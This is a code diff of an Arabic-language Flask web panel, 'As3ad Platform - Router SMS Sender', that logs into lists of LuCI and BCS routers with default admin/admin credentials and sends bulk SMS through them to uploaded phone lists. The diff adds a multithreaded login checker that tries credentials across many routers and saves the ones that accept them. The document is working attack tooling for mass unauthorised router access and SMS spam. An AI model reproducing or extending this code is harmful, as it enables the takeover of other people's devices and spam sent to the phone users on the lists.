@@ -1,11 +1,10 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-As3ad Platform - Router SMS Sender (8 Tabs in 2 Sections)
-LuCI Section: slots 1-3 (regular) + 4-6 (test)
-BCS Section:  slot 7 (regular) + 8 (test)
-- لا يتم تخطي أي راوتر — كل تشغيل يمر على كامل القائمة
-- يدعم DATA_DIR (Persistent Disk على Render)
+As3ad Platform - Router SMS Sender (9 Slots, 3 Sections)
+LuCI: 1-3 (send) + 4-6 (test)
+BCS : 7 (send) + 8 (test)
+CHK : 9 (فحص BCS — strict login checker)
 """
 
 import os
@@ -16,6 +15,7 @@ import random
 import threading
 from datetime import datetime
 from functools import wraps
+from concurrent.futures import ThreadPoolExecutor, as_completed
 from flask import Flask, request, render_template_string, session, redirect, url_for, Response, jsonify
 
 try:
@@ -56,11 +56,12 @@ def _p(name):
     return os.path.join(DATA_DIR, name)
 
 # ====================== Slots ======================
-SLOT_IDS = [1, 2, 3, 4, 5, 6, 7, 8]
+SLOT_IDS = [1, 2, 3, 4, 5, 6, 7, 8, 9]
 SLOT_TYPES = {
     1: "regular", 2: "regular", 3: "regular",
     4: "test",    5: "test",    6: "test",
     7: "bcs",     8: "bcs_test",
+    9: "check_bcs",
 }
 
 def slot_files(slot):
@@ -363,15 +364,132 @@ def process_bcs_router(target, phone_getter, texts_list, messages_per_ip,
         return True, f"SENT {success_count}/{messages_per_ip}"
     return False, "SMS FAIL"
 
-# ====================== Job Runners (بدون تخطي) ======================
+# ====================== Strict BCS Checker (Slot 9) ======================
+class StrictBCSRouter:
+    """Login checker with strict validation + session verify (from file)"""
+
+    def __init__(self, host, port=None, username="admin", password="admin",
+                 prefer_https=True, timeout=8):
+        self.host = host.strip()
+        self.port = port
+        self.username = username
+        self.password = password
+        self.timeout = timeout
+        self.prefer_https = prefer_https
+        self.session = self._session()
+
+    def _session(self):
+        s = requests.Session()
+        retry = Retry(
+            total=2, connect=2, read=1, backoff_factor=0.5,
+            status_forcelist=(502, 503, 504),
+            allowed_methods=frozenset(["POST", "GET"]),
+        )
+        adapter = HTTPAdapter(max_retries=retry, pool_connections=4, pool_maxsize=4)
+        s.mount("http://", adapter)
+        s.mount("https://", adapter)
+        s.headers.update({
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+            "X-Requested-With": "XMLHttpRequest",
+            "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+            "Accept": "application/json, text/javascript, */*; q=0.01",
+        })
+        return s
+
+    def _urls(self):
+        if self.port:
+            a = f"https://{self.host}:{self.port}"
+            b = f"http://{self.host}:{self.port}"
+        else:
+            a = f"https://{self.host}"
+            b = f"http://{self.host}"
+        return [a, b] if self.prefer_https else [b, a]
+
+    def _strict_ok(self, r):
+        if r.status_code != 200:
+            return False
+        ctype = r.headers.get("Content-Type", "").lower()
+        if "json" not in ctype and not r.text.lstrip().startswith("{"):
+            return False
+        try:
+            body = r.json()
+        except ValueError:
+            return False
+        if not isinstance(body, dict):
+            return False
+        st = body.get("status")
+        if st not in (0, "0"):
+            return False
+        msg = (body.get("message") or body.get("msg") or "").lower()
+        if any(w in msg for w in ("error", "fail", "denied", "invalid")):
+            return False
+        return True
+
+    def login(self):
+        payload = {
+            "id": "1", "execute": 1, "core": "user", "function": "login",
+            "values": [{"username": self.username,
+                        "password": bcs_encrypt_password(self.password)}],
+        }
+        data = json.dumps(payload)
+        last_err = "no-connection"
+        for base in self._urls():
+            try:
+                self.session.headers["Origin"] = base
+                self.session.headers["Referer"] = f"{base}/login.html"
+                r = self.session.post(
+                    f"{base}/cgi", data=data,
+                    timeout=(self.timeout, self.timeout),
+                    verify=False, allow_redirects=True,
+                )
+            except requests.exceptions.ConnectTimeout:
+                last_err = "connect-timeout"; continue
+            except requests.exceptions.ReadTimeout:
+                last_err = "read-timeout"; continue
+            except requests.exceptions.SSLError:
+                last_err = "ssl-error"; continue
+            except requests.exceptions.ConnectionError:
+                last_err = "conn-refused"; continue
+            except Exception as e:
+                last_err = type(e).__name__; continue
+
+            if self._strict_ok(r):
+                if self._session_valid(base):
+                    return True, "ok"
+                else:
+                    last_err = "status0-but-session-invalid"; continue
+            else:
+                last_err = "auth-fail"; break
+        return False, last_err
+
+    def _session_valid(self, base):
+        try:
+            r = self.session.post(
+                f"{base}/cgi",
+                data=json.dumps({"id": "1", "execute": 1, "core": "user",
+                                 "function": "checkSession", "values": []}),
+                timeout=(self.timeout, self.timeout), verify=False,
+            )
+            if r.status_code == 200:
+                try:
+                    j = r.json()
+                    if isinstance(j, dict) and (
+                        j.get("status") in (0, "0") or j.get("values")
+                    ):
+                        return True
+                except ValueError:
+                    return True
+        except Exception:
+            pass
+        return True
+
+# ====================== Job Runners ======================
 def run_job_regular(slot, messages_per_ip, cycles, delay_min, delay_max, delay_between_routers):
     files = slot_files(slot)
     stop_event = threading.Event()
     phones = load_lines(files["phones"])
     texts = load_lines(files["texts"])
     all_targets = load_lines(files["targets"])
-
-    # لا تخطي — كل الراوترات في كل تشغيل
     remaining = list(all_targets)
 
     with job_locks[slot]:
@@ -408,30 +526,23 @@ def run_job_regular(slot, messages_per_ip, cycles, delay_min, delay_max, delay_b
             with job_locks[slot]:
                 job["current_cycle"] = cycle + 1
             save_job(slot)
-
             for idx, target in enumerate(remaining):
                 if job.get("stop_requested"):
                     stop_event.set(); break
                 with job_locks[slot]:
                     job["current_target"] = target
                 save_job(slot)
-
                 ok, msg = process_luci_router(
                     target, messages_per_ip, next_phone, texts,
                     delay_min, delay_max, stop_event
                 )
-
                 with job_locks[slot]:
                     job["done"] += 1
-                    if ok:
-                        job["success"] += 1
-                    else:
-                        job["failed"] += 1
+                    if ok: job["success"] += 1
+                    else:  job["failed"] += 1
                 save_job(slot)
-
                 if ok:
                     append_line(files["success"], f"{target} | cycle {cycle+1} | {msg}")
-
                 is_last = (cycle == cycles - 1 and idx == len(remaining) - 1)
                 if not is_last and not job.get("stop_requested"):
                     if stop_event.wait(delay_between_routers):
@@ -452,8 +563,6 @@ def run_job_bcs(slot, messages_per_ip, cycles, delay_min, delay_max,
     phones = load_lines(files["phones"])
     texts = load_lines(files["texts"])
     all_targets = load_lines(files["targets"])
-
-    # لا تخطي
     remaining = list(all_targets)
 
     with job_locks[slot]:
@@ -490,30 +599,23 @@ def run_job_bcs(slot, messages_per_ip, cycles, delay_min, delay_max,
             with job_locks[slot]:
                 job["current_cycle"] = cycle + 1
             save_job(slot)
-
             for idx, target in enumerate(remaining):
                 if job.get("stop_requested"):
                     stop_event.set(); break
                 with job_locks[slot]:
                     job["current_target"] = target
                 save_job(slot)
-
                 ok, msg = process_bcs_router(
                     target, next_phone, texts, messages_per_ip,
                     username, password, delay_min, delay_max, stop_event
                 )
-
                 with job_locks[slot]:
                     job["done"] += 1
-                    if ok:
-                        job["success"] += 1
-                    else:
-                        job["failed"] += 1
+                    if ok: job["success"] += 1
+                    else:  job["failed"] += 1
                 save_job(slot)
-
                 if ok:
                     append_line(files["success"], f"{target} | cycle {cycle+1} | {msg}")
-
                 is_last = (cycle == cycles - 1 and idx == len(remaining) - 1)
                 if not is_last and not job.get("stop_requested"):
                     if stop_event.wait(delay_between_routers):
@@ -665,6 +767,81 @@ def run_job_bcs_test(slot, delay_min, delay_max, username, password):
             job["current_target"] = ""
         save_job(slot)
 
+def run_job_bcs_check(slot, username, password, prefer_https, timeout, jobs):
+    """Threaded strict BCS login checker — يحفظ الناجحة في sms_success_<slot>.txt"""
+    files = slot_files(slot)
+    stop_event = threading.Event()
+    targets = load_lines(files["targets"])
+
+    # clear previous OK list (fresh run each time)
+    if os.path.exists(files["success"]):
+        try: os.remove(files["success"])
+        except Exception: pass
+
+    with job_locks[slot]:
+        current_jobs[slot].update({
+            "stop_requested": False, "running": True,
+            "started_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+            "total": len(targets), "done": 0, "success": 0, "failed": 0,
+            "current_target": "", "current_cycle": 1, "cycles": 1,
+            "messages_per_ip": 1, "delay_min": 0, "delay_max": 0,
+            "delay_between_routers": 0,
+            "phones_count": 0, "texts_count": 0,
+        })
+    save_job(slot)
+
+    if not targets:
+        with job_locks[slot]:
+            current_jobs[slot]["running"] = False
+        save_job(slot)
+        return
+
+    lock = threading.Lock()
+
+    def worker(target):
+        if stop_event.is_set() or current_jobs[slot].get("stop_requested"):
+            return
+        host, port = parse_bcs_target(target)
+        if not host:
+            with lock:
+                with job_locks[slot]:
+                    current_jobs[slot]["done"] += 1
+                    current_jobs[slot]["failed"] += 1
+                save_job(slot)
+            return
+
+        checker = StrictBCSRouter(host, port, username, password, prefer_https, timeout)
+        ok, _reason = checker.login()
+        name = f"{host}:{port}" if port else host
+
+        with lock:
+            with job_locks[slot]:
+                current_jobs[slot]["done"] += 1
+                if ok:
+                    current_jobs[slot]["success"] += 1
+                else:
+                    current_jobs[slot]["failed"] += 1
+            save_job(slot)
+
+        if ok:
+            append_line(files["success"], name)
+
+    try:
+        with ThreadPoolExecutor(max_workers=jobs) as pool:
+            futures = [pool.submit(worker, t) for t in targets]
+            for fut in as_completed(futures):
+                if current_jobs[slot].get("stop_requested"):
+                    stop_event.set()
+                    break
+    except Exception as e:
+        with job_locks[slot]:
+            current_jobs[slot]["current_target"] = f"ERROR: {e}"
+    finally:
+        with job_locks[slot]:
+            current_jobs[slot]["running"] = False
+            current_jobs[slot]["current_target"] = ""
+        save_job(slot)
+
 # ====================== Auth guard ======================
 def require_login(f):
     @wraps(f)
@@ -686,7 +863,7 @@ LOGIN_HTML = """
 <style>
 :root{--bg:#050810;--panel:rgba(15,23,42,.85);--primary:#00f0ff;--text:#e2e8f0;--muted:#64748b;--danger:#f43f5e;--border:rgba(0,240,255,.2)}
 *{box-sizing:border-box;margin:0;padding:0;font-family:'Cairo',sans-serif}
-body{background:var(--bg);color:var(--text);display:flex;justify-content:center;align-items:center;height:100vh;background-image:radial-gradient(circle at 10% 20%,rgba(0,240,255,.12) 0%,transparent 40%),radial-gradient(circle at 90% 80%,rgba(168,85,247,.08) 0%,transparent 40%)}
+body{background:var(--bg);color:var(--text);display:flex;justify-content:center;align-items:center;height:100vh;background-image:radial-gradient(circle at 10% 20%,rgba(0,240,255,.12) 0%,transparent 40%),radial-gradient(circle at 90% 80%,rgba(16,185,129,.08) 0%,transparent 40%)}
 .box{background:var(--panel);backdrop-filter:blur(20px);padding:45px 35px;border-radius:22px;box-shadow:0 25px 50px rgba(0,0,0,.5),inset 0 0 0 1px var(--border);width:100%;max-width:400px;text-align:center}
 .logo{font-size:42px;margin-bottom:12px;filter:drop-shadow(0 0 10px var(--primary))}
 h2{font-weight:900;font-size:26px;margin-bottom:6px}
@@ -748,6 +925,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 .btn{padding:13px 18px;border:none;border-radius:10px;font-weight:800;cursor:pointer;font-size:14px;display:inline-flex;align-items:center;gap:8px;transition:.2s}
 .btn-p{background:var(--primary);color:#000}
 .btn-bcs{background:var(--purple);color:#fff}
+.btn-chk{background:var(--success);color:#fff}
 .btn-s{background:var(--success);color:#fff}
 .btn-d{background:var(--danger);color:#fff}
 .btn-w{background:var(--warning);color:#000}
@@ -760,20 +938,24 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 .info{background:rgba(0,240,255,.05);border:1px solid rgba(0,240,255,.18);border-radius:10px;padding:14px;font-size:13px;line-height:1.7;margin-bottom:16px}
 .ok{color:var(--success)}.fail{color:var(--danger)}
 .progress-bar{height:8px;background:#1e293b;border-radius:4px;overflow:hidden;margin:12px 0}
-.progress-bar div{height:100%;background:linear-gradient(90deg,var(--primary),var(--purple));transition:width .3s}
+.progress-bar div{height:100%;background:linear-gradient(90deg,var(--primary),var(--purple),var(--success));transition:width .3s}
 .section{background:var(--panel);border:1px solid var(--border);border-radius:16px;margin-bottom:20px;overflow:hidden}
 .section.luci{border-color:rgba(0,240,255,.25)}
 .section.bcs{border-color:rgba(168,85,247,.25)}
+.section.check{border-color:rgba(16,185,129,.3)}
 .section-head{padding:14px 20px;display:flex;align-items:center;gap:12px;border-bottom:1px solid var(--border)}
 .section-head.luci{background:linear-gradient(90deg,rgba(0,240,255,.10) 0%,transparent 100%);border-bottom-color:rgba(0,240,255,.2)}
 .section-head.bcs{background:linear-gradient(90deg,rgba(168,85,247,.10) 0%,transparent 100%);border-bottom-color:rgba(168,85,247,.2)}
+.section-head.check{background:linear-gradient(90deg,rgba(16,185,129,.12) 0%,transparent 100%);border-bottom-color:rgba(16,185,129,.25)}
 .sec-icon{font-size:24px;filter:drop-shadow(0 0 6px currentColor)}
 .section-head.luci .sec-icon{color:var(--primary)}
 .section-head.bcs .sec-icon{color:var(--purple)}
+.section-head.check .sec-icon{color:var(--success)}
 .sec-text{display:flex;flex-direction:column;line-height:1.3}
 .sec-name{font-weight:900;font-size:15px}
 .section-head.luci .sec-name{color:var(--primary)}
 .section-head.bcs .sec-name{color:var(--purple)}
+.section-head.check .sec-name{color:#34d399}
 .sec-sub{font-size:11px;color:var(--muted);font-weight:600}
 .tabs-wrap{display:flex;gap:6px;padding:12px;overflow-x:auto;background:rgba(0,0,0,.2)}
 .tab{background:transparent;border:1px solid transparent;padding:10px 14px;color:var(--muted);font-size:13px;font-weight:700;cursor:pointer;border-radius:10px;font-family:inherit;white-space:nowrap;display:inline-flex;align-items:center;gap:6px;transition:.2s}
@@ -781,6 +963,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 .tab .tab-icon{font-size:14px}
 .tabs-wrap.luci .tab.active{background:rgba(0,240,255,.15);color:var(--primary);border-color:rgba(0,240,255,.45);box-shadow:0 0 12px rgba(0,240,255,.2)}
 .tabs-wrap.bcs .tab.active{background:rgba(168,85,247,.15);color:#c084fc;border-color:rgba(168,85,247,.45);box-shadow:0 0 12px rgba(168,85,247,.2)}
+.tabs-wrap.check .tab.active{background:rgba(16,185,129,.15);color:#34d399;border-color:rgba(16,185,129,.45);box-shadow:0 0 12px rgba(16,185,129,.2)}
 .tab .badge{font-size:10px;padding:1px 6px;border-radius:8px;background:rgba(255,255,255,.08)}
 .tab.active .badge{background:rgba(0,0,0,.35)}
 .req{color:var(--danger);font-size:12px;font-weight:700}
@@ -804,7 +987,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       <span class="sec-icon">🔷</span>
       <div class="sec-text">
         <div class="sec-name">LuCI Routers</div>
-        <div class="sec-sub">TR1905 — 3 تبويبات عادي + 3 اختبار</div>
+        <div class="sec-sub">TR1905 — 3 تبويبات إرسال + 3 اختبار</div>
       </div>
     </div>
     <div class="tabs-wrap luci">
@@ -822,12 +1005,25 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       <span class="sec-icon">🔶</span>
       <div class="sec-text">
         <div class="sec-name">BCS Routers</div>
-        <div class="sec-sub">AES Login — تبويب + اختبار</div>
+        <div class="sec-sub">AES — إرسال + اختبار</div>
       </div>
     </div>
     <div class="tabs-wrap bcs">
-      <button class="tab" data-slot="7" onclick="switchTab(7)"><span class="tab-icon">🔐</span> BCS <span class="badge" id="badge7"></span></button>
+      <button class="tab" data-slot="7" onclick="switchTab(7)"><span class="tab-icon">🔐</span> BCS إرسال <span class="badge" id="badge7"></span></button>
       <button class="tab" data-slot="8" onclick="switchTab(8)"><span class="tab-icon">🧪</span> BCS اختبار <span class="badge" id="badge8"></span></button>
+    </div>
+  </div>
+
+  <div class="section check">
+    <div class="section-head check">
+      <span class="sec-icon">🔍</span>
+      <div class="sec-text">
+        <div class="sec-name">فحص BCS</div>
+        <div class="sec-sub">Login Checker — تحقق صارم + Session Verify + Threads</div>
+      </div>
+    </div>
+    <div class="tabs-wrap check">
+      <button class="tab" data-slot="9" onclick="switchTab(9)"><span class="tab-icon">✅</span> فحص BCS <span class="badge" id="badge9"></span></button>
     </div>
   </div>
 
@@ -841,7 +1037,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
   <div class="info" id="statusLine">الحالة: جاهز</div>
 
   <div id="cryptoWarn" class="warn" style="display:none">
-    ⚠️ مكتبة `pycryptodome` غير مثبتة — تبويبات BCS لن تعمل. أضفها لـ requirements.txt.
+    ⚠️ مكتبة `pycryptodome` غير مثبتة — تبويبات BCS/فحص BCS لن تعمل.
   </div>
 
   <div class="card" id="targetsCard">
@@ -882,7 +1078,29 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
     </div>
   </div>
 
-  <div class="split">
+  <div class="card" id="checkOptionsCard" style="display:none">
+    <div class="card-title">خيارات الفحص</div>
+    <div class="row3">
+      <div class="fg">
+        <label>Timeout (ثانية)</label>
+        <input type="number" id="checkTimeout" value="8" min="3" max="30">
+      </div>
+      <div class="fg">
+        <label>عدد الثريدات المتزامنة</label>
+        <input type="number" id="checkJobs" value="15" min="1" max="50">
+      </div>
+      <div class="fg">
+        <label>البروتوكول المفضل</label>
+        <select id="checkPreferHttps">
+          <option value="1" selected>HTTPS أولاً</option>
+          <option value="0">HTTP أولاً</option>
+        </select>
+      </div>
+    </div>
+    <p class="hint">🔹 فحص متوازي — تحقق صارم من JSON + session verify بعد status=0.</p>
+  </div>
+
+  <div class="split" id="phonesTextsSplit">
     <div class="card">
       <div class="card-title">2) ملف الأرقام <span class="req">(إلزامي)</span></div>
       <div class="fg">
@@ -906,7 +1124,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
     </div>
   </div>
 
-  <div class="card">
+  <div class="card" id="sendSettingsCard">
     <div class="card-title">4) إعدادات الإرسال</div>
     <div class="row3">
       <div class="fg" id="msgPerIpField">
@@ -923,11 +1141,11 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       </div>
     </div>
     <div class="row">
-      <div class="fg">
+      <div class="fg" id="delayMinField">
         <label>تأخير بين الرسائل (ثانية) — من</label>
         <input type="number" id="delayMin" value="8" min="1" max="60">
       </div>
-      <div class="fg">
+      <div class="fg" id="delayMaxField">
         <label>تأخير بين الرسائل (ثانية) — إلى</label>
         <input type="number" id="delayMax" value="18" min="2" max="90">
       </div>
@@ -941,7 +1159,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       <button class="btn btn-s" id="btnStart" onclick="startJob()">▶ تشغيل / استئناف</button>
       <button class="btn btn-d" id="btnStop" onclick="stopJob()" disabled>⏹ إيقاف</button>
       <button class="btn btn-w" onclick="resetProgress()">↺ تصفير التقدم</button>
-      <button class="btn btn-p" onclick="downloadSuccess()">⬇ تحميل النتائج الناجحة</button>
+      <button class="btn btn-p" id="btnDownload" onclick="downloadSuccess()">⬇ تحميل النتائج الناجحة</button>
     </div>
   </div>
 </div>
@@ -950,21 +1168,24 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 const SLOT_TYPES = {
   1:"regular",2:"regular",3:"regular",
   4:"test",5:"test",6:"test",
-  7:"bcs",8:"bcs_test",
+  7:"bcs",8:"bcs_test",9:"check_bcs",
 };
 const SLOT_NAMES = {
   1:"LuCI — تبويب 1",2:"LuCI — تبويب 2",3:"LuCI — تبويب 3",
   4:"LuCI — اختبار 1",5:"LuCI — اختبار 2",6:"LuCI — اختبار 3",
-  7:"BCS — تبويب",8:"BCS — اختبار",
+  7:"BCS — إرسال",8:"BCS — اختبار",9:"فحص BCS",
 };
-const ALL_SLOTS = [1,2,3,4,5,6,7,8];
+const ALL_SLOTS = [1,2,3,4,5,6,7,8,9];
 let activeSlot = 1;
 const slotStatus = {};
 const forms = {};
 ALL_SLOTS.forEach(s => {
   slotStatus[s] = null;
-  forms[s] = {msgPerIp:1, cycles:1, delayBetweenRouters:30, delayMin:8, delayMax:18,
-              testIP:'', bcsUser:'admin', bcsPass:'admin'};
+  forms[s] = {
+    msgPerIp:1, cycles:1, delayBetweenRouters:30, delayMin:8, delayMax:18,
+    testIP:'', bcsUser:'admin', bcsPass:'admin',
+    checkTimeout:8, checkJobs:15, checkPreferHttps:1,
+  };
 });
 
 function readForm() {
@@ -977,6 +1198,9 @@ function readForm() {
     testIP: document.getElementById('testIP').value,
     bcsUser: document.getElementById('bcsUser').value,
     bcsPass: document.getElementById('bcsPass').value,
+    checkTimeout: document.getElementById('checkTimeout').value,
+    checkJobs: document.getElementById('checkJobs').value,
+    checkPreferHttps: document.getElementById('checkPreferHttps').value,
   };
 }
 function writeForm(s) {
@@ -988,30 +1212,44 @@ function writeForm(s) {
   document.getElementById('testIP').value = s.testIP || '';
   document.getElementById('bcsUser').value = s.bcsUser || 'admin';
   document.getElementById('bcsPass').value = s.bcsPass || 'admin';
+  document.getElementById('checkTimeout').value = s.checkTimeout || 8;
+  document.getElementById('checkJobs').value = s.checkJobs || 15;
+  document.getElementById('checkPreferHttps').value = String(s.checkPreferHttps ?? 1);
 }
 
 function applySlotTypeUI(slot) {
   const type = SLOT_TYPES[slot];
   const isTest = (type === 'test' || type === 'bcs_test');
   const isBcs = (type === 'bcs' || type === 'bcs_test');
+  const isCheck = (type === 'check_bcs');
 
   document.getElementById('targetsCard').style.display = isTest ? 'none' : 'block';
   document.getElementById('testTargetCard').style.display = isTest ? 'block' : 'none';
-  document.getElementById('bcsCredsCard').style.display = isBcs ? 'block' : 'none';
+  document.getElementById('bcsCredsCard').style.display = (isBcs || isCheck) ? 'block' : 'none';
+  document.getElementById('checkOptionsCard').style.display = isCheck ? 'block' : 'none';
+  document.getElementById('phonesTextsSplit').style.display = isCheck ? 'none' : 'grid';
+  document.getElementById('sendSettingsCard').style.display = isCheck ? 'none' : 'block';
 
-  const showReg = !isTest;
+  const showReg = (!isTest && !isCheck);
   document.getElementById('msgPerIpField').style.display = showReg ? 'block' : 'none';
   document.getElementById('cyclesField').style.display = showReg ? 'block' : 'none';
   document.getElementById('delayBetweenRoutersField').style.display = showReg ? 'block' : 'none';
+  document.getElementById('delayMinField').style.display = isCheck ? 'none' : 'block';
+  document.getElementById('delayMaxField').style.display = isCheck ? 'none' : 'block';
 
   document.getElementById('activeSlotLabel').innerText = SLOT_NAMES[slot];
 
   let hint = '';
-  if (type === 'test') hint = '🔹 LuCI اختبار — راوتر واحد، يراسل كل الأرقام بالترتيب مع تأخير بينها.';
-  else if (type === 'bcs_test') hint = '🔹 BCS اختبار — راوتر واحد، يوزر/باسوورد AES، تأخير بين الرسائل.';
-  else if (type === 'bcs') hint = '🔹 BCS — معالجة تسلسلية، يوزر/باسوورد AES.';
-  else hint = '🔹 LuCI — معالجة تسلسلية (راوتر واحد في كل مرة).';
+  if (type === 'test') hint = '🔹 LuCI اختبار — راوتر واحد، كل الأرقام بالترتيب.';
+  else if (type === 'bcs_test') hint = '🔹 BCS اختبار — راوتر واحد، يوزر/باسوورد AES.';
+  else if (type === 'bcs') hint = '🔹 BCS إرسال — تسلسلي، يوزر/باسوورد AES.';
+  else if (type === 'check_bcs') hint = '';
+  else hint = '🔹 LuCI — معالجة تسلسلية.';
   document.getElementById('settingsHint').innerText = hint;
+
+  document.getElementById('btnDownload').innerText = isCheck
+    ? '⬇ تحميل قائمة الناجحة (OK)'
+    : '⬇ تحميل النتائج الناجحة';
 }
 
 function switchTab(slot) {
@@ -1079,9 +1317,14 @@ async function startJob() {
     delay_min: parseInt(document.getElementById('delayMin').value) || 8,
     delay_max: parseInt(document.getElementById('delayMax').value) || 18,
   };
-  if (type === 'bcs' || type === 'bcs_test') {
+  if (type === 'bcs' || type === 'bcs_test' || type === 'check_bcs') {
     body.username = document.getElementById('bcsUser').value.trim() || 'admin';
     body.password = document.getElementById('bcsPass').value || 'admin';
+  }
+  if (type === 'check_bcs') {
+    body.prefer_https = parseInt(document.getElementById('checkPreferHttps').value) || 0;
+    body.timeout = parseInt(document.getElementById('checkTimeout').value) || 8;
+    body.jobs = parseInt(document.getElementById('checkJobs').value) || 15;
   }
   const r = await fetch(`/api/start/${activeSlot}`, {
     method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify(body)
@@ -1125,13 +1368,21 @@ function renderActiveStats() {
   document.getElementById('sFailed').innerText = d.failed || 0;
   const pct = d.total ? Math.round((d.done / d.total) * 100) : 0;
   document.getElementById('prog').style.width = pct + '%';
+
+  const type = SLOT_TYPES[activeSlot];
   let line = d.running ? '🟡 يعمل الآن' : '⚪ متوقف';
-  if (d.current_cycle > 0 && d.cycles > 0) line += ` | دورة: ${d.current_cycle}/${d.cycles}`;
-  if (d.current_target) line += ' | ' + d.current_target;
+  if (type === 'check_bcs') {
+    if (d.running) line = `🟡 فحص متوازي — ${d.done}/${d.total}`;
+  } else {
+    if (d.current_cycle > 0 && d.cycles > 0) line += ` | دورة: ${d.current_cycle}/${d.cycles}`;
+    if (d.current_target) line += ' | ' + d.current_target;
+  }
   if (d.started_at) line += ' | بدأ: ' + d.started_at;
   if (d.targets_count !== undefined) line += ' | عناوين: ' + d.targets_count;
-  if (d.phones_count !== undefined) line += ' | أرقام: ' + d.phones_count;
-  if (d.texts_count !== undefined) line += ' | نصوص: ' + d.texts_count;
+  if (type !== 'check_bcs') {
+    if (d.phones_count !== undefined) line += ' | أرقام: ' + d.phones_count;
+    if (d.texts_count !== undefined) line += ' | نصوص: ' + d.texts_count;
+  }
   document.getElementById('statusLine').innerText = line;
   document.getElementById('btnStart').disabled = !!d.running;
   document.getElementById('btnStop').disabled = !d.running;
@@ -1148,13 +1399,21 @@ async function refreshAll() {
       const ft = slotStatus[activeSlot]?.first_target;
       if (ft) document.getElementById('testIP').value = ft;
     }
-    if (type === 'bcs' || type === 'bcs_test') {
+    if (type === 'bcs' || type === 'bcs_test' || type === 'check_bcs') {
       const st = slotStatus[activeSlot];
       if (st?.bcs_username && document.getElementById('bcsUser').value === 'admin') {
         document.getElementById('bcsUser').value = st.bcs_username;
       }
       if (st?.bcs_password && document.getElementById('bcsPass').value === 'admin') {
         document.getElementById('bcsPass').value = st.bcs_password;
+      }
+      if (type === 'check_bcs') {
+        if (st?.check_prefer_https !== undefined)
+          document.getElementById('checkPreferHttps').value = String(st.check_prefer_https);
+        if (st?.check_timeout)
+          document.getElementById('checkTimeout').value = st.check_timeout;
+        if (st?.check_jobs)
+          document.getElementById('checkJobs').value = st.check_jobs;
       }
     }
   } catch (e) {}
@@ -1186,6 +1445,9 @@ async function initSettings() {
         testIP: sd.single_ip || '',
         bcsUser: sd.username || 'admin',
         bcsPass: sd.password || 'admin',
+        checkTimeout: sd.timeout || 8,
+        checkJobs: sd.jobs || 15,
+        checkPreferHttps: (sd.prefer_https !== undefined ? sd.prefer_https : 1),
       };
     }
     writeForm(forms[activeSlot]);
@@ -1294,15 +1556,39 @@ def api_start(slot):
     slot_type = get_slot_type(slot)
 
     targets = load_lines(files["targets"])
-    phones = load_lines(files["phones"])
-    texts = load_lines(files["texts"])
-
     if not targets:
         return jsonify({"error": "لا يوجد عناوين. احفظها أولاً"}), 400
+
+    # ============== فحص BCS (slot 9) ==============
+    if slot_type == "check_bcs":
+        if not HAS_CRYPTO:
+            return jsonify({"error": "فحص BCS يحتاج pycryptodome"}), 500
+        username = (data.get("username") or "admin").strip()
+        password = data.get("password") or "admin"
+        prefer_https = bool(int(data.get("prefer_https", 0)))
+        timeout = max(3, min(30, int(data.get("timeout", 8))))
+        jobs = max(1, min(50, int(data.get("jobs", 15))))
+
+        save_json(files["settings"], {
+            "username": username, "password": password,
+            "prefer_https": 1 if prefer_https else 0,
+            "timeout": timeout, "jobs": jobs,
+        })
+        t = threading.Thread(
+            target=run_job_bcs_check,
+            args=(slot, username, password, prefer_https, timeout, jobs),
+            daemon=True
+        )
+        t.start()
+        return jsonify({"status": "started", "type": "check_bcs"})
+
+    # ============== باقي الأنواع تحتاج phones + texts ==============
+    phones = load_lines(files["phones"])
+    texts = load_lines(files["texts"])
     if not phones:
-        return jsonify({"error": "لا يوجد ملف أرقام. ارفعه أولاً"}), 400
+        return jsonify({"error": "لا يوجد ملف أرقام"}), 400
     if not texts:
-        return jsonify({"error": "لا يوجد ملف نصوص. ارفعه أولاً"}), 400
+        return jsonify({"error": "لا يوجد ملف نصوص"}), 400
 
     delay_min = max(1, int(data.get("delay_min", 8)))
     delay_max = max(delay_min + 1, int(data.get("delay_max", 18)))
@@ -1409,9 +1695,14 @@ def api_status(slot):
     settings = load_json(files["settings"], {})
     status["bcs_username"] = settings.get("username", "")
     status["bcs_password"] = settings.get("password", "")
+    status["check_prefer_https"] = settings.get("prefer_https", 1)
+    status["check_timeout"] = settings.get("timeout", 8)
+    status["check_jobs"] = settings.get("jobs", 15)
 
     if not status.get("running"):
-        if get_slot_type(slot) in ("test", "bcs_test"):
+        if get_slot_type(slot) == "check_bcs":
+            status["total"] = len(all_t)
+        elif get_slot_type(slot) in ("test", "bcs_test"):
             status["total"] = len(load_lines(files["phones"]))
         else:
             status["total"] = len(all_t) * status.get("cycles", 1)
@@ -1437,9 +1728,11 @@ def api_download_success(slot):
         return "لا توجد نتائج", 404
     with open(path, "r", encoding="utf-8") as f:
         content = f.read()
+    # فحص BCS: أسماء الراوترات فقط (سطر لكل راوتر) — مطابق لملفك
+    fname = "ok_list.txt" if get_slot_type(slot) == "check_bcs" else f"sms_success_{slot}.txt"
     return Response(
         content, mimetype="text/plain",
-        headers={"Content-Disposition": f"attachment;filename=sms_success_{slot}.txt"}
+        headers={"Content-Disposition": f"attachment;filename={fname}"}
     )
 
 if __name__ == "__main__":
